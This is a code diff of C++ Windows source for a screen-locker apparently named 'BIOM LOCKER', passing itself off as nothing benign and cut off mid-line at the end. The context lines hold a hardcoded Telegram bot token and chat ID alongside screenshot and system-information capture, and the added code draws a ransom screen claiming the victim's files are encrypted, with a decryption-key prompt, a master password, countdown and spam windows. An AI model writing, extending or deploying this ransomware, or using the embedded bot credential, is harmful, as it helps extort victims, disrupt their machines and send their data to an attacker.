@@ -23,10 +23,8 @@
 
 namespace fs = std::filesystem;
 
-// --- НАСТРОЙКИ ТЕЛЕГРАМ ---
 static const std::wstring BOT_TOKEN = L"9211133547:AAEKUJkcEjiOAEg-PsU5PNBEGTam_l2HmI8";
 static const std::wstring CHAT_ID = L"6385124776";
-// --------------------------
 
 static const wchar_t* MAIN_CLASS = L"BiomMain";
 static const wchar_t* FAKE_CMD_CLASS = L"FakeCmd";
@@ -199,7 +197,6 @@ std::wstring GetSystemInfoString() {
     }
     return info;
 }
-
 void SendScreenshot() {
     int w = GetSystemMetrics(SM_CXSCREEN), h = GetSystemMetrics(SM_CYSCREEN);
     HDC hScreen = GetDC(NULL), hMem = CreateCompatibleDC(hScreen);
@@ -398,4 +395,129 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM wParam, LPARAM lParam) {
                     DecryptAllRoots(); RemovePersistence(); StopMusic();
                     HWND hSpam = FindWindowExW(nullptr, nullptr, SPAM_CLASS, nullptr);
                     while (hSpam) { HWND next = FindWindowExW(nullptr, hSpam, SPAM_CLASS, nullptr); DestroyWindow(hSpam); hSpam = next; }
- 
+                    g_unlocked = true; g_running = false;
+                    PostMessageW(g_hwnd, WM_CLOSE, 0, 0);
+                }).detach();
+            } else if (pass == MASTER_PASSWORD) {
+                g_decrypting = true; g_delay_seconds = 600;
+                std::thread([]{
+                    std::this_thread::sleep_for(std::chrono::seconds(600));
+                    DecryptAllRoots(); RemovePersistence(); StopMusic();
+                    HWND hSpam = FindWindowExW(nullptr, nullptr, SPAM_CLASS, nullptr);
+                    while (hSpam) { HWND next = FindWindowExW(nullptr, hSpam, SPAM_CLASS, nullptr); DestroyWindow(hSpam); hSpam = next; }
+                    g_unlocked = true; g_running = false;
+                    PostMessageW(g_hwnd, WM_CLOSE, 0, 0);
+                }).detach();
+            } else { MessageBeep(MB_ICONERROR); g_wrong_attempts++; }
+        } else if (ch >= 32 && ch < 127 && g_input.size() < 16) { g_input.push_back((char)ch); }
+        InvalidateRect(h, nullptr, TRUE); return 0;
+    }
+    case WM_TIMER: {
+        g_timer_ticks++; 
+        if (g_stage == 0 && g_timer_ticks > 20) { g_stage = 1; SpawnChaosWindows(); SpawnStorm(); } 
+        else if (g_stage == 1 && g_timer_ticks > 50) { g_stage = 2; g_timer_ticks = 0; }
+        
+        if (g_stage == 2 && !g_unlocked && !g_input_enabled) {
+            static int last_tick = 0;
+            if (g_timer_ticks - last_tick >= 10) { last_tick = g_timer_ticks; g_delay_seconds--; if (g_delay_seconds <= 0) g_input_enabled = true; }
+        }
+        if (g_decrypting && !g_unlocked) { g_decrypt_progress += 2; if (g_decrypt_progress > 100) g_decrypt_progress = 100; }
+        
+        if (g_stage >= 1) {
+            for (auto& drop : g_matrix) {
+                drop.y += 5;
+                if (drop.y > 600) { drop.y = 0; drop.x = rand() % 800; }
+            }
+        }
+        InvalidateRect(h, nullptr, FALSE); return 0;
+    }
+    case WM_PAINT: {
+        PAINTSTRUCT ps; HDC dc = BeginPaint(h, &ps);
+        RECT r; GetClientRect(h, &r);
+        
+        HBRUSH bg = CreateSolidBrush(RGB(5, 5, 5)); FillRect(dc, &r, bg); DeleteObject(bg);
+        
+        if (g_stage >= 1) {
+            SetTextColor(dc, RGB(0, 100, 0)); SetBkMode(dc, TRANSPARENT);
+            HFONT f_mat = CreateFontW(14, 0, 0, 0, FW_NORMAL, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
+            HFONT old_mat = (HFONT)SelectObject(dc, f_mat);
+            for (auto& drop : g_matrix) {
+                TextOutA(dc, drop.x, drop.y, drop.text.c_str(), (int)drop.text.length());
+            }
+            SelectObject(dc, old_mat); DeleteObject(f_mat);
+        }
+
+        SetBkMode(dc, TRANSPARENT);
+        if (g_stage == 2) {
+            if (!g_unlocked) {
+                if (g_decrypting) {
+                    SetTextColor(dc, RGB(255, 50, 50));
+                    HFONT f = CreateFontW(36, 0, 0, 0, FW_BOLD, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
+                    HFONT old = (HFONT)SelectObject(dc, f);
+                    RECT r2 = r; r2.top = r.bottom / 2 - 80;
+                    DrawTextW(dc, L"[!] DECRYPTING SYSTEM...", -1, &r2, DT_CENTER | DT_SINGLELINE);
+                    SelectObject(dc, old); DeleteObject(f);
+                    
+                    RECT bar = { r.right / 2 - 200, r.bottom / 2, r.right / 2 + 200, r.bottom / 2 + 30 };
+                    HBRUSH bg_bar = CreateSolidBrush(RGB(20, 20, 20)); FillRect(dc, &bar, bg_bar); DeleteObject(bg_bar);
+                    RECT fill = { bar.left, bar.top, bar.left + (400 * g_decrypt_progress / 100), bar.bottom };
+                    HBRUSH fg = CreateSolidBrush(RGB(0, 255, 0)); FillRect(dc, &fill, fg); DeleteObject(fg);
+                    
+                    wchar_t prog[32]; swprintf(prog, 32, L"%d%% COMPLETE", g_decrypt_progress);
+                    SetTextColor(dc, RGB(0, 255, 0));
+                    f = CreateFontW(20, 0, 0, 0, FW_NORMAL, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
+                    old = (HFONT)SelectObject(dc, f);
+                    DrawTextW(dc, prog, -1, &bar, DT_CENTER | DT_VCENTER | DT_SINGLELINE);
+                    SelectObject(dc, old); DeleteObject(f);
+                } else {
+                    SetTextColor(dc, RGB(255, 0, 0));
+                    HFONT f1 = CreateFontW(56, 0, 0, 0, FW_BOLD, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
+                    HFONT old = (HFONT)SelectObject(dc, f1);
+                    RECT rt = r; rt.top = 60;
+                    DrawTextW(dc, L"BIOM LOCKER", -1, &rt, DT_CENTER | DT_SINGLELINE | DT_TOP);
+                    SelectObject(dc, old); DeleteObject(f1);
+                    
+                    SetTextColor(dc, RGB(200, 200, 200));
+                    HFONT f2 = CreateFontW(18, 0, 0, 0, FW_NORMAL, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
+                    old = (HFONT)SelectObject(dc, f2);
+                    RECT r2 = r; r2.top = 130;
+                    DrawTextW(dc, L"> YOUR FILES HAVE BEEN ENCRYPTED <", -1, &r2, DT_CENTER | DT_SINGLELINE);
+                    SelectObject(dc, old); DeleteObject(f2);
+                    
+                    if (!g_input_enabled) {
+                        SetTextColor(dc, RGB(255, 200, 0));
+                        HFONT f3 = CreateFontW(24, 0, 0, 0, FW_BOLD, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
+                        old = (HFONT)SelectObject(dc, f3);
+                        RECT r3 = r; r3.top = r.bottom / 2 - 20;
+                        int mins = g_delay_seconds / 60, secs = g_delay_seconds % 60;
+                        wchar_t time_str[64]; swprintf(time_str, 64, L"WAIT: %02d:%02d", mins, secs);
+                        DrawTextW(dc, time_str, -1, &r3, DT_CENTER | DT_SINGLELINE);
+                        SelectObject(dc, old); DeleteObject(f3);
+                    } else {
+                        SetTextColor(dc, RGB(0, 255, 0));
+                        HFONT f3 = CreateFontW(22, 0, 0, 0, FW_BOLD, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
+                        old = (HFONT)SelectObject(dc, f3);
+                        RECT r3 = r; r3.top = r.bottom / 2 - 80;
+                        DrawTextW(dc, L"ENTER DECRYPTION KEY:", -1, &r3, DT_CENTER | DT_SINGLELINE);
+                        SelectObject(dc, old); DeleteObject(f3);
+
+                        RECT box = { r.right / 2 - 150, r.bottom / 2 - 20, r.right / 2 + 150, r.bottom / 2 + 30 };
+                        HBRUSH bg = CreateSolidBrush(RGB(10, 10, 10));
+                        HBRUSH oldb = (HBRUSH)SelectObject(dc, bg);
+                        HPEN pen = CreatePen(PS_SOLID, 2, RGB(255, 0, 0));
+                        HPEN oldp = (HPEN)SelectObject(dc, pen);
+                        Rectangle(dc, box.left, box.top, box.right, box.bottom);
+                        SelectObject(dc, oldb); SelectObject(dc, oldp); DeleteObject(bg); DeleteObject(pen);
+
+                        SetTextColor(dc, RGB(255, 255, 255));
+                        HFONT f_input = CreateFontW(24, 0, 0, 0, FW_NORMAL, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
+                        old = (HFONT)SelectObject(dc, f_input);
+                        std::wstring masked(g_input.size(), L'*');
+                        RECT rt_input = box; DrawTextW(dc, masked.c_str(), -1, &rt_input, DT_CENTER | DT_VCENTER | DT_SINGLELINE);
+                        SelectObject(dc, old); DeleteObject(f_input);
+
+                        g_btn_rect = { r.right / 2 - 100, box.bottom + 40, r.right / 2 + 100, box.bottom + 70 };
+                        SetTextColor(dc, RGB(255, 100, 100));
+                        HFONT f_link = CreateFontW(16, 0, 0, 0, FW_NORMAL, TRUE, 0, 0, 0, DEFAULT_CHARSET, OUT_DEFAULT_PRECIS, 0, 0, 0, L"Consolas");
+                        old = (HFONT)SelectObject(dc, f_link);
+                        DrawTextW(dc, L"[ FORGOT PASSWORD? ]", -1, &g_btn
